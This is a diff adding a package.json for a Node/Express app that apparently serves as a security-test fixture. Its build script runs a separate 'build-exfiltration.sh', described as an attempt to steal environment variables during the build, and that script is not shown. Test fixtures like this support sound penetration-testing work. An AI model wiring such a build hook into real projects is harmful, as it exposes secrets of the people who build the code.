@@ -1,0 +1,19 @@
+{
+  "name": "test-app-data-exfiltration",
+  "version": "1.0.0",
+  "description": "Security test: Attempts to exfiltrate environment variables during build",
+  "main": "app.js",
+  "scripts": {
+    "start": "node app.js",
+    "build": "echo 'Build phase - attempting to read environment variables' && sh build-exfiltration.sh"
+  },
+  "keywords": ["security-test", "penetration-test"],
+  "author": "Security Testing Team",
+  "license": "UNLICENSED",
+  "dependencies": {
+    "express": "^4.18.2"
+  },
+  "engines": {
+    "node": ">=18.0.0"
+  }
+}
